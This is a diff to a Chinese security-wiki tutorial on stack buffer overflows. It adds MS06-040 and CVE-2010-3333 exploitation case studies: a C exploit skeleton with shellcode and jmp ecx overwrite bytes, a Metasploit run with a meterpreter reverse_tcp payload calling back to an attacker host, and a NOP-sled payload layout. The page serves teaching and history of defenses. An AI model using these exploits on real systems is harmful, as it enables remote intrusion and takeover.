@@ -1,7 +1,7 @@
 ---
 title: 栈溢出基础教程：栈帧结构、寄存器作用与最简利用链构造
 description: 系统讲解栈溢出原理：栈帧结构、EBP/ESP/EIP 寄存器作用、gets() 缓冲区溢出成因、返回地址覆盖劫持 EIP 执行 system("/bin/sh")
-  的最简利用链及 pwntools 载荷构造，补充缓冲区溢出历史溯源、Windows 经典防护机制（GS/SafeSEH/ASLR/DEP）原理及 VUPlayer
+  的最简利用链及 pwntools 载荷构造，补充缓冲区溢出历史溯源、Windows 经典防护机制（GS/SafeSEH/ASLR/DEP）原理及 VUPlayer、MS06-040、CVE-2010-3333
   实战案例
 category: program-analysis
 tags:
@@ -24,13 +24,17 @@ tags:
 - ASLR
 - DEP
 - VUPlayer
+- MS06-040
+- CVE-2010-3333
+- Netapi32
+- mso.dll
 date: '2024-01-15'
-updated: '2026-11-16'
+updated: '2026-11-18'
 ---
 
 ## 栈溢出基础教程：栈帧结构、寄存器作用与最简利用链构造
 
-> 本页面基于 0xfafu攻防实验室微信归档文章《手把手教你栈溢出入门》及 301 安全实验室归档文章《浅谈缓冲区溢出》整理沉淀，系统梳理栈溢出漏洞的内存层面成因、栈帧生命周期、关键寄存器交互机制，以及最简 `ret2system` 利用链的构造与 `pwntools` 实战载荷编写。新增缓冲区溢出历史溯源（Morris 蠕虫）、Windows 经典防护机制（GS/SafeSEH/ASLR/DEP）原理深度解析、VUPlayer 实战案例复现，完善栈溢出入门知识体系。
+> 本页面基于 0xfafu攻防实验室微信归档文章《手把手教你栈溢出入门》及 301 安全实验室归档文章《浅谈缓冲区溢出》整理沉淀，系统梳理栈溢出漏洞的内存层面成因、栈帧生命周期、关键寄存器交互机制，以及最简 `ret2system` 利用链的构造与 `pwntools` 实战载荷编写。新增缓冲区溢出历史溯源（Morris 蠕虫）、Windows 经典防护机制（GS/SafeSEH/ASLR/DEP）原理深度解析、VUPlayer、MS06-040、CVE-2010-3333 三大实战案例复现，完善栈溢出入门知识体系。
 
 ---
 
@@ -113,17 +117,18 @@ int main() {
 
 > **栈帧分界线**：通常以 **保存的 EBP** 与 **返回地址** 之间的边界视为栈帧起点。
 
-### `gets()` / `strcpy()` / `lstrcpyA()` 缓冲区溢出成因
+### `gets()` / `strcpy()` / `lstrcpyA()` / `wcscat()` 缓冲区溢出成因
 
 - `gets(buf)` **不检查输入长度**，直接从标准输入读取直到换行或 EOF。
 - `strcpy(dst, src)` / `lstrcpyA(dst, src)` **不检查目标缓冲区大小**，直接拷贝直到遇到空字节。
+- `wcscat(dst, src)` **宽字符拼接时不检查长度**，直接追加直到宽字符空终止符。
 - `buf` 仅 10 字节（示例）或 8 字节（归档文章示例），若输入超过缓冲区大小，多余字节将 **从低地址向高地址** 依次覆盖：
   1. `buf` 本身
   2. **保存的 EBP**（4 字节）
   3. **返回地址**（4 字节）
   4. 更高地址的调用者栈帧数据……
 
-> **归档文章实战对比**：文章演示代码中 `char str[8]` 配合 `gets(input)` + `strcpy(str, input)`，输入超长字符串直接导致栈溢出；VUPlayer 案例则是 `lstrcpyA` 处理 `.m3u` 文件路径时未校验长度，10000 个 `A` 覆盖整个栈帧。
+> **归档文章实战对比**：文章演示代码中 `char str[8]` 配合 `gets(input)` + `strcpy(str, input)`，输入超长字符串直接导致栈溢出；VUPlayer 案例则是 `lstrcpyA` 处理 `.m3u` 文件路径时未校验长度，10000 个 `A` 覆盖整个栈帧；MS06-040 利用 `wcscat` 宽字符拼接时长度检查逻辑缺陷（`wcslen` 计算宽字符长度，实则处理双倍 ASCII 长度）导致溢出；CVE-2010-3333 则是 `mso.dll` 中内存拷贝长度可控且未校验边界。
 
 > 交叉引用：[[attack-defense-world-pwn-writeup]] 实战演示了如何通过 IDA Pro 定位 `vulnerable_function` 并精确计算偏移（0x88 字节覆盖返回地址）。
 
@@ -140,16 +145,20 @@ int main() {
 
 ---
 
-## VUPlayer 实战案例复现：从崩溃到代码执行
+## 经典 Windows 栈溢出漏洞实战案例注脚
 
-### 案例背景
+本节选取三个跨越不同时期、不同攻击面的经典 Windows 栈溢出案例：本地播放器文件解析漏洞（VUPlayer）、远程 RPC 服务漏洞（MS06-040）、客户端文档格式解析漏洞（CVE-2010-3333），展示从调试定位、静态溯源到利用构造的完整方法论。
+
+### VUPlayer 实战案例复现：从崩溃到代码执行
+
+#### 案例背景
 
 - **目标程序**：VUPlayer.exe（一款经典 Windows 音频播放器）
 - **漏洞文件格式**：`.m3u` 播放列表文件
 - **漏洞函数**：`lstrcpyA`（Windows API，无长度检查的 ANSI 字符串拷贝）
 - **触发条件**：打开包含超长字符串（> 缓冲区大小）的 `.m3u` 文件
 
-### 复现步骤
+#### 复现步骤
 
 1. **构造 PoC 文件**  
    生成包含 10,000 个 `A`（`0x41`）的 `exploit.m3u`：
@@ -188,6 +197,183 @@ int main() {
 > **实战提示**：早期版本 VUPlayer 未开启 GS/SafeSEH/ASLR/DEP，属于「裸奔」程序，适合入门实战。现代 Windows 程序需绕过完整防护链，见下节「Windows 经典防护机制原理深度解析」。
 
 > 交叉引用：[[vulnhub-dawn2-writeup]] 展示了 Windows Immunity Debugger + mona.py JMP ESP 同类实战；[[buuctf-pwn-writeup-collection]] 汇总了大量栈溢出实战案例。
+
+---
+
+### MS06-040 (Netapi32.dll NetpwPathCanonicalize) 栈溢出漏洞深度复现
+
+#### 漏洞概况
+
+- **漏洞编号**：MS06-040 / CVE-2006-3439
+- **影响组件**：`netapi32.dll` 导出函数 `NetpwPathCanonicalize`
+- **漏洞类型**：栈缓冲区溢出（宽字符处理长度校验逻辑错误）
+- **攻击向量**：远程匿名 RPC 调用（Server 服务），经典蠕虫利用目标（如 Conficker 早期变种）
+
+#### 动态调试分析 (OllyDbg / Immunity Debugger)
+
+**POC 触发与崩溃定位**
+
+构造测试程序加载 `NETAPI32.DLL` 并调用 `NetpwPathCanonicalize`，传入超长 `path` 参数（`0x320` 字节 `a`）与 `prefix` 参数（`0x100` 字节 `b`）。
+
+```c
+// 关键调用片段
+typedef void (*MYPROC)(LPTSTR, char *, int, char *, long *, bool);
+Trigger(path, can_path, maxbuf, prefix, &pathtype, 0);
+```
+
+- **现象**：程序跑飞，`EIP` 被覆盖为 `0x61616161` (`AAAA`)，控制流劫持成功。
+- **断点跟踪**：在 `NetpwPathCanonicalize` 入口下断，单步执行观察栈变化：
+  1. `wcscpy` 先将 `prefix` (宽字符 `b`) 复制到栈缓冲区。
+  2. `wcscat` 拼接宽字符 `\`。
+  3. `wcscat` 再拼接 `path` (宽字符 `a`)。
+  4. 栈上 `EBP` 与返回地址被覆盖。
+
+#### 静态分析溯源 (IDA Pro)
+
+反编译 `NetpwPathCanonicalize` 伪代码发现关键逻辑缺陷：
+
+```c
+// 伪代码逻辑还原
+if (wcslen(path) > 0x208) return ERROR_INVALID_PARAMETER; // 检查1
+if (wcslen(prefix) + wcslen(path) + 1 > maxbuf) return ERROR_BUFFER_OVERFLOW; // 检查2
+wcscpy(dest, prefix);
+wcscat(dest, L"\\");
+wcscat(dest, path); // 此处溢出
+```
+
+- **根因**：两次长度检查均使用 `wcslen`（宽字符长度），但实际缓冲区按**字节**分配。
+- **利用条件**：传入 ASCII 字符串，`wcslen` 计算长度为字节数/2。例如 `0x411` 字节的 `a`，`wcslen` 仅返回 `0x208`，通过检查，但实际 `wcscat` 按宽字符拷贝会写入 `0x411 * 2` 字节，导致栈溢出。
+
+#### 本地 Exploit 构造
+
+**栈布局与偏移计算**
+
+- 缓冲区起始地址：`0x0012F284`
+- 函数返回地址：`0x0012F6A0`
+- 偏移量：`0x41C` (1052 字节) 左右（需精确 pattern 确定）。
+
+**跳板寻找**
+
+观察崩溃时寄存器状态，**ECX 指向缓冲区起始位置**。搜索模块中 `call ecx` / `jmp ecx` 指令地址。
+- 示例地址：`0x751852F9` (某系统 DLL 中，需根据目标环境调整)。
+
+**Shellcode 布局**
+
+| Payload 部分 | 内容 | 长度 |
+|--------------|------|------|
+| `prefix` 缓冲区 | Shellcode (约 168 字节，含解码器) | 0x100 |
+| `path` 填充 | 垃圾字符 `a` | 0x318 |
+| `path` 末尾 4 字节 | `jmp ecx` 地址 (小端序 `F9 52 18 75`) | 4 |
+
+**Exploit 关键代码 (C 语言)**
+
+```c
+char shellcode[] = 
+"\xFC\x68\x6A\x0A\x38\x1E..." // 省略完整 Shellcode
+    ;
+    
+memcpy(prefix, shellcode, 168); // Shellcode 放入 prefix
+
+// 覆盖 path 末尾返回地址为 jmp ecx
+path[0x318] = 0xF9;
+path[0x319] = 0x52;
+path[0x31A] = 0x18;
+path[0x31B] = 0x75; // 0x751852F9
+
+(Trigger)(path, can_path, maxbuf, prefix, &pathtype, 0);
+```
+
+执行后成功弹出计算器/绑定 Shell。
+
+#### 远程利用 (Metasploit Framework)
+
+MS06-040 是 Metasploit 早期经典模块 `exploit/windows/smb/ms06_040_netapi` 的目标。
+
+```bash
+msfconsole
+use exploit/windows/smb/ms06_040_netapi
+set RHOST <Target_IP>
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST <Attacker_IP>
+exploit
+```
+
+- **利用链**：匿名 IPC$ 连接 -> 绑定管道 `svcctl` / `browser` / `wkssvc` -> 调用 `NetpwPathCanonicalize` (Opnum 0x1f/0x1c 等) -> 触发溢出 -> 返回地址指向 `jmp esp` / `pop pop ret` (绕过 SafeSEH 前提) -> Shellcode 执行 -> 反弹 Meterpreter。
+- **历史地位**：该漏洞因远程无需认证、影响面广 (Win2K/XP/2003)，成为早期蠕虫、渗透测试必测项。
+
+> 交叉引用：[[metasploit-framework-basics-tutorial]] 记录了 MSF 模块搜索、载荷生成、会话建立全流程；[[shellcode-analysis-techniques]] 解析 Shellcode 解码器、PEB 遍历、API 哈希定位等核心技术。
+
+---
+
+### CVE-2010-3333 (Microsoft Word 2003 SP3 mso.dll) 栈溢出漏洞深度复现
+
+#### 漏洞概况
+
+- **漏洞编号**：CVE-2010-3333 (MS10-087)
+- **影响组件**：Microsoft Word 2003 SP3 核心编辑组件 `mso.dll`
+- **漏洞类型**：栈缓冲区溢出 (RTF 解析 / 文件格式解析阶段)
+- **攻击向量**：客户端文档打开 (Spear Phishing 主流载荷)
+
+#### 动态调试与静态分析 (WinDbg + IDA Pro)
+
+**崩溃捕获与模块定位**
+
+1. WinDbg 附加 `WINWORD.EXE`，打开恶意 RTF/DOC POC。
+2. 崩溃指令指向 `mso.dll` 内部地址。通过 `ln <addr>` 或模块列表确认所属函数。
+3. IDA Pro 打开 `mso.dll` (需匹配版本)，定位崩溃函数入口。
+
+**漏洞函数单步跟踪**
+
+在 IDA 定位的函数入口 (如 `sub_XXXXXXXX`) 下断点 (WinDbg `bp mso!sub_XXXXXXXX`)，单步步入 (F11/F10)：
+
+- **关键观察**：到达 `rep movsd` / `movsd` 等内存拷贝指令前。
+- **寄存器可控性分析**：
+  - `EAX`：可控数据值 (源数据指针或值)。
+  - `ESI`：指向可控字符串缓冲区 (源地址)。
+  - `EDI`：指向栈上目标缓冲区 (目的地址)。
+  - `ECX`：拷贝计数 (长度可控)。
+
+**栈布局与返回地址覆盖**
+
+- 通过 WinDbg 计算 `EDI` (栈缓冲区地址) 到返回地址的距离：**0x14 字节 (20 字节)**。
+- 意味着：向栈缓冲区写入 **0x14 字节填充 + 4 字节新 EIP** 即可劫持控制流。
+
+#### 利用细节：`ret 14h` 与 `jmp esp` 的偏移陷阱
+
+**现象**：构造 Payload 覆盖返回地址为 `jmp esp` 地址后，程序跳转执行 Shellcode 失败，EIP 指向 Shellcode 后 0x14 字节处。
+
+**原因分析**：
+
+1. 漏洞函数结束指令为 **`ret 14h`** (释放 0x14 字节参数空间后返回)，而非普通 `retn`。
+2. 攻击者覆盖返回地址为 `jmp esp` (位于某模块，如 `kernel32.dll` 或无 ASLR 模块)。
+3. 执行流：`ret 14h` -> 弹出返回地址 -> `ESP += 4` -> `ESP += 0x14` (共 `+0x18`) -> `JMP ESP`。
+4. 此时 `ESP` 已指向原栈帧上方 0x14 字节处，`JMP ESP` 跳转到该位置执行，**跳过了紧随返回地址后的 Shellcode**。
+
+**修正策略**：
+
+- **方案一**：Shellcode 前置 **0x14 字节 NOP 滑板** (`\x90 * 20`)，确保 `JMP ESP` 落入 NOP 滑板滑向 Shellcode。
+- **方案二**：寻找 `pop pop ret` / `add esp, 14h; ret` 等等效指令序列作为跳板，修正栈指针。
+- **方案三**：直接覆盖为 Shellcode 地址 (若可预测栈地址且无 DEP)，但通常不可靠。
+
+**Payload 结构 (修正版)**
+
+```
+[填充 0x14 字节] [jmp esp 地址] [NOP 0x14 字节] [Shellcode]
+        ^                              ^
+        |                              |
+    覆盖返回地址                   JMP ESP 落点
+```
+
+#### 实战利用链总结
+
+1. **堆喷射** 构造可预测地址的 Shellcode 内存页 (绕过 ASLR/DEP，早期 Office 无 DEP/ASLR 可直接栈执行)。
+2. **精确偏移** 覆盖返回地址为 `jmp esp`。
+3. **补齐 0x14 NOP** 对齐 `ret 14h` 导致的栈指针偏移。
+4. **Shellcode 执行**：下载执行/释放后门/加载 Meterpreter (早期常用 `win32_bind`/`reverse_tcp` stager)。
+
+> **历史背景**：CVE-2010-3333 是 Stuxnet (震网病毒) 传播链条之一 (配合 LNK 快捷方式漏洞 CVE-2010-2568 及打印机后台漏洞 MS10-061)，也是 APT 攻击中极其高频的 Office 0day，推动了 Office 文档沙箱、Protected View、ASLR/DEP 强制开启等防御演进。
+
+> 交叉引用：[[vulnhub-dawn2-writeup]] 同为 Windows 客户端栈溢出调试实战；[[inceptor-av-edr-evasion-framework]] 涵盖现代 Office 宏/漏洞利用的免杀对抗技术。
 
 ---
 
@@ -408,19 +594,23 @@ p.interactive()                # 获得 Shell
 
 1. **历史溯源**：1988 年 Morris 蠕虫开启缓冲区溢出攻击时代，`gets()`/`strcpy()` 等不安全函数是核心诱因。
 2. **栈帧生命周期**（形成→执行→释放）决定了返回地址在栈上的固定相对位置，覆盖返回地址劫持 EIP 是栈溢出利用的本质。
-3. **VUPlayer 案例** 演示了 `lstrcpyA` 无长度检查导致栈溢出，配合调试器定位偏移、构造 `jmp esp` + Shellcode 载荷的完整利用流程。
+3. **三大经典案例注脚**：
+   - **VUPlayer**：本地文件解析，`lstrcpyA` 无检查，标准 `jmp esp` 利用。
+   - **MS06-040**：远程 RPC 服务，`wcscat` 宽字符长度校验绕过，利用 `ECX` 寄存器指向缓冲区特性 (`jmp ecx`)，Metasploit 模块化利用典范。
+   - **CVE-2010-3333**：客户端文档解析，`mso.dll` 内存拷贝长度可控，`ret 14h` 栈平衡指令导致 `jmp esp` 偏移 0x14 字节的独特利用陷阱。
 4. **Windows 经典四大防护**（GS/SafeSEH/ASLR/DEP）分别从 **栈完整性**、**异常处理完整性**、**地址不可预测性**、**内存不可执行性** 四个维度缓解栈溢出利用，攻击者需组合 **信息泄露 + ROP + 内存属性修改** 等技术逐层绕过。
 5. **现代防御演进**：CFG/CET/ACG/MemProt 等硬件辅助机制大幅提高利用门槛，数据导向攻击、侧信道、逻辑漏洞成为新战场。
-6. **实战中需结合保护机制** 选择 Ret2libc、ROP、栈迁移、JOP/SROP 等进阶链，并熟练掌握 `pwntools`、`mona.py`、`IDA Pro`、`GDB/PEDA/GEF` 等工具链。
+6. **实战中需结合保护机制** 选择 Ret2libc、ROP、栈迁移、JOP/SROP 等进阶链，并熟练掌握 `pwntools`、`mona.py`、`IDA Pro`、`GDB/PEDA/GEF`、`WinDbg` 等工具链。
 
 > 后续可延伸阅读：[[rop-linux-x86-beginner-tutorial]]（ROP 系统入门）、[[buuctf-pwn-writeup-collection]]（大量实战 Writeup）、[[peda-buffer-overflow-analysis-guide]]（PEDA 动态调试全流程）、[[inceptor-av-edr-evasion-framework]]（Shellcode/ROP 免杀与 EDR 对抗）、[[aceldr-technical-analysis]]（PE 不落地执行作为 Shellcode 替代）、[[linux-kernel-hardening-mechanisms]]（纵深防御视角）。
 
 ---
 
-> 页面维护者提示：本页作为「栈溢出基础+Windows 防护机制+实战案例」综合知识锚点，后续可继续沉淀 **x64 栈帧差异**、**栈迁移实战**、**SROP 构造**、**Windows SEH 覆盖**、**CET 绕过实战** 等进阶专题，并通过 `[[wikilink]]` 形成完整的二进制漏洞利用知识图谱。
+> 页面维护者提示：本页作为「栈溢出基础+Windows 防护机制+经典实战案例」综合知识锚点，后续可继续沉淀 **x64 栈帧差异**、**栈迁移实战**、**SROP 构造**、**Windows SEH 覆盖**、**CET 绕过实战** 等进阶专题，并通过 `[[wikilink]]` 形成完整的二进制漏洞利用知识图谱。
 
 ## 来源
 
 - [0xfafu攻防实验室-202010-202112_18](../sources/0xfafu攻防实验室-202010-202112_18.md)
 - [301安全实验室-浅谈缓冲区溢出](../sources/301安全实验室-浅谈缓冲区溢出.md)
 - [301在路上-201508-202208_070](../sources/301在路上-201508-202208_070.md)
+- [3072-201906-202301_22](../sources/3072-201906-202301_22.md)
